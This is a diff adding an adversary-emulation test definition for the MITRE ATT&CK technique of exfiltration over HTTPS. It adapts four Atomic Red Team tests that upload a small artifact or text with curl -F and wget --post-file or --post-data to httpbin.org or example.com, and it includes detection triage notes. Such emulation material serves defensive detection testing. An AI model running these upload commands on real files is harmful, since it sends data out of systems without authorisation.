@@ -1,0 +1,203 @@
+attack_technique: T1048.002
+display_name: 'Exfiltration Over Alternative Protocol: Exfiltration Over Asymmetric Encrypted Non-C2 Protocol'
+tactics:
+  - exfiltration
+description: |
+  Adversaries send data out over encrypted protocols separate from their command channel, most often HTTPS uploads to file-sharing services or their own servers with curl, wget or PowerShell.
+defenses:
+  - Blocking anonymous file-sharing services and inspecting HTTPS uploads from servers.
+tests:
+  - id: ffd5550f-428c-4ff1-89f3-69b8451a8ce7
+    name: File uploaded over HTTPS with curl (Windows)
+    description: Uploads a file over HTTPS with curl.exe over HTTPS.
+    source:
+      type: art
+      art_guid: 1cdf2fb0-51b6-4fd8-96af-77020d5f1bf0
+      art_name: Exfiltrate data HTTPS using curl windows
+      changes: The file is ART's 10-byte artifact from the hash-pinned manifest; TLS certificates are checked (ART
+        passes -k); file.io's anonymous upload API is gone (it answers 405), so the default endpoint is httpbin.org,
+        which echoes uploads back; point upload_url at a file-sharing service your controls should block; success
+        checks the endpoint received the file.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internet
+    input_arguments:
+      curl_path:
+        description: curl.exe to use.
+        type: string
+        default: C:\Windows\System32\curl.exe
+      upload_url:
+        description: Upload endpoint. Point it at a file-sharing service your controls should block.
+        type: string
+        default: https://httpbin.org/post
+    dependencies:
+      - tool: art-t1048-002-artifact
+      - check: if (Test-Path "#{curl_path}") { exit 0 } else { exit 1 }
+        shell: powershell
+        description: curl.exe exists
+    execute:
+      shell: powershell
+      command: |
+        $out = & "#{curl_path}" -s -F "file=@#{tool:art-t1048-002-artifact}" #{upload_url} 2>&1 | Out-String
+        Write-Output $out
+        if ($out -notmatch 'T1048\.002') { exit 1 }
+        exit 0
+    success_criteria: The endpoint receives the uploaded file.
+    cleanup:
+      shell: powershell
+      command: Write-Output "Nothing to clean up"
+    analyst_notes:
+      triage: HTTPS uploads by command-line tools (curl -F, wget --post-file) to file-sharing services (file.io
+        and similar) or unknown hosts; POST bodies from shells to new domains.
+      false_positives: Developers and scripts use curl and wget; uploads of files to anonymous sharing services
+        are the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1048/002/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1048.002/T1048.002.yaml
+  - id: 53388941-1dda-4b34-acb2-67e735cbad08
+    name: File uploaded over HTTPS with curl (Linux, macOS)
+    description: Uploads a file over HTTPS with curl over HTTPS.
+    source:
+      type: art
+      art_guid: 4a4f31e2-46ea-4c26-ad89-f09ad1d5fe01
+      art_name: Exfiltrate data HTTPS using curl freebsd,linux or macos
+      changes: The file is ART's 10-byte artifact from the hash-pinned manifest; file.io's anonymous upload API
+        is gone (it answers 405), so the default endpoint is httpbin.org, which echoes uploads back; point upload_url
+        at a file-sharing service your controls should block; success checks the endpoint received the file.
+    platforms:
+      - macos
+      - linux
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internet
+    input_arguments:
+      upload_url:
+        description: Upload endpoint. Point it at a file-sharing service your controls should block.
+        type: string
+        default: https://httpbin.org/post
+    dependencies:
+      - tool: art-t1048-002-artifact
+    execute:
+      shell: bash
+      command: |
+        out=$(curl -s -F "file=@#{tool:art-t1048-002-artifact}" -F "maxDownloads=1" -F "autoDelete=true" #{upload_url})
+        echo "$out"
+        echo "$out" | grep -q "T1048.002" || exit 1
+    success_criteria: The endpoint receives the uploaded file.
+    cleanup:
+      shell: sh
+      command: 'true'
+    analyst_notes:
+      triage: HTTPS uploads by command-line tools (curl -F, wget --post-file) to file-sharing services (file.io
+        and similar) or unknown hosts; POST bodies from shells to new domains.
+      false_positives: Developers and scripts use curl and wget; uploads of files to anonymous sharing services
+        are the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1048/002/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1048.002/T1048.002.yaml
+  - id: 6ece7e2d-f312-41dd-b6db-b1f6762b94a3
+    name: File posted over HTTPS with wget --post-file
+    description: Posts a file's contents to an HTTPS endpoint with wget --post-file.
+    source:
+      type: art
+      art_guid: 7ccdfcfa-6707-46bc-b812-007ab6ff951c
+      art_name: Exfiltrate data in a file over HTTPS using wget
+      changes: The file is ART's 10-byte artifact from the hash-pinned manifest; TLS certificates are checked (ART
+        turns checking off); example.com rejects POSTs, so an HTTP error response (wget exit 8) still counts, because
+        the data was sent; success checks the request went out.
+    platforms:
+      - linux
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internet
+    input_arguments:
+      endpoint_domain:
+        description: Endpoint to post to.
+        type: string
+        default: https://example.com/
+    dependencies:
+      - tool: art-t1048-002-artifact
+      - check: command -v wget >/dev/null 2>&1
+        shell: sh
+        description: wget is installed
+    execute:
+      shell: sh
+      command: |
+        wget --post-file="#{tool:art-t1048-002-artifact}" --timeout=5 -O /dev/null #{endpoint_domain}; r=$?
+        echo "wget exited $r"
+        [ $r -eq 0 ] || [ $r -eq 8 ] || exit 1
+    success_criteria: wget sends the file.
+    cleanup:
+      shell: sh
+      command: 'true'
+    analyst_notes:
+      triage: HTTPS uploads by command-line tools (curl -F, wget --post-file) to file-sharing services (file.io
+        and similar) or unknown hosts; POST bodies from shells to new domains.
+      false_positives: Developers and scripts use curl and wget; uploads of files to anonymous sharing services
+        are the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1048/002/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1048.002/T1048.002.yaml
+  - id: 0d9550f7-3293-4b1f-b14a-44d91c5f7d66
+    name: Text posted over HTTPS with wget --post-data
+    description: Posts a short text to an HTTPS endpoint with wget --post-data.
+    source:
+      type: art
+      art_guid: 8bec51da-7a6d-4346-b941-51eca448c4b0
+      art_name: Exfiltrate data as text over HTTPS using wget
+      changes: TLS certificates are checked (ART turns checking off); an HTTP error response (wget exit 8) still
+        counts, because the data was sent; success checks the request went out.
+    platforms:
+      - linux
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: true
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internet
+    input_arguments:
+      endpoint_domain:
+        description: Endpoint to post to.
+        type: string
+        default: https://example.com/
+    dependencies:
+      - check: command -v wget >/dev/null 2>&1
+        shell: sh
+        description: wget is installed
+    execute:
+      shell: sh
+      command: |
+        wget --post-data="msg=SimTestT1048.002" --timeout=5 -O /dev/null #{endpoint_domain}; r=$?
+        echo "wget exited $r"
+        [ $r -eq 0 ] || [ $r -eq 8 ] || exit 1
+    success_criteria: wget sends the text.
+    cleanup:
+      shell: sh
+      command: 'true'
+    analyst_notes:
+      triage: HTTPS uploads by command-line tools (curl -F, wget --post-file) to file-sharing services (file.io
+        and similar) or unknown hosts; POST bodies from shells to new domains.
+      false_positives: Developers and scripts use curl and wget; uploads of files to anonymous sharing services
+        are the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1048/002/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1048.002/T1048.002.yaml
